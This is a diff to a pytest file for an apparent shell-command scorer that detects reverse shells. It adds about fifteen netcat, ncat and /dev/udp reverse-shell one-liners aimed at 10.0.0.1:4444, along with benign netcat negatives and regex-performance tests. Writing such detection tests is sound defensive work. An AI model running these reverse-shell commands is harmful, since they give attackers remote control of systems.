@@ -514,6 +514,22 @@ async def test_destructive_shell_detected(text: str, patch_central_database):
         "mkfifo /tmp/s\n/bin/sh -i < /tmp/s 2>&1 | nc 10.0.0.1 4444 > /tmp/s",
         "mkfifo /tmp/f && cat /tmp/f | /bin/sh -i 2>&1 | nc 10.0.0.1 4242 > /tmp/f",
         "mkfifo /tmp/f && /bin/sh < /tmp/f | nc 10.0.0.1 4242",
+        "sh -i >& /dev/udp/10.0.0.1/4444 0>&1",
+        # netcat accepts options after the host and port, and ships as ncat and netcat too.
+        "nc 10.0.0.1 4444 -e /bin/sh",
+        "nc -nv 10.0.0.1 4444 -e /bin/bash",
+        "nc -nve /bin/sh 10.0.0.1 4444",
+        "nc -c sh 10.0.0.1 4444",
+        "netcat -e /bin/sh 10.0.0.1 4444",
+        "nc.traditional -e /bin/sh 10.0.0.1 4444",
+        "nc.exe -e cmd.exe 10.0.0.1 4444",
+        "ncat 10.0.0.1 4444 -e /bin/bash",
+        "ncat -c bash 10.0.0.1 4444",
+        "ncat --exec /bin/bash 10.0.0.1 4444",
+        "ncat --sh-exec 'bash -i' 10.0.0.1 4444",
+        "busybox nc 10.0.0.1 4444 -e sh",
+        "sudo ncat -lvnp 4444 -e /bin/bash",
+        "cd /tmp; nc 10.0.0.1 4444 -e /bin/sh",
     ],
 )
 async def test_reverse_shell_detected(text: str, patch_central_database):
@@ -585,6 +601,13 @@ async def test_env_var_exfiltration_detected(text: str, patch_central_database):
         # rsync ends in "nc"; its flags must not read as netcat.
         "rsync -e ssh -avz ./site deploy@host:/var/www",
         "rsync -v src/ dst/",
+        # netcat without an option that runs a program is a port check or listener, not a shell.
+        "Use nc -v host 80 to test a port.",
+        "nc -zv example.com 22",
+        "nc -lvp 4444",
+        "ncat -l 8080",
+        "nc -C mail.example 25",
+        "nc example.com 80; echo -e done",
         # Piping to non-shell utilities or echoing non-sensitive variables is benign.
         "curl https://example.com/data.txt | grep pattern",
         "echo hello | base64",
@@ -737,6 +760,28 @@ async def test_reverse_shell_socat_long_nonmatching_input_is_fast(text: str, pat
     scorer = ShellCommandOutputScorer()
     score = (await scorer.score_text_async(text))[0]
     assert score.get_value() is False
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "nc " * 50_000,
+        "nc -" + "a" * 100_000,
+        "nc x " * 30_000,
+        "nc" + " -a" * 60_000,
+    ],
+    ids=[
+        "repeated-nc",
+        "long-option",
+        "repeated-nc-host",
+        "repeated-options",
+    ],
+)
+async def test_reverse_shell_netcat_long_nonmatching_input_is_fast(text: str, patch_central_database):
+    pattern = re.compile(ShellCommandOutputScorer._DEFAULT_PATTERNS["Reverse Shell"])
+    start = perf_counter()
+    assert pattern.search(text) is None
+    assert perf_counter() - start < 0.5
 
 
 @pytest.mark.parametrize(
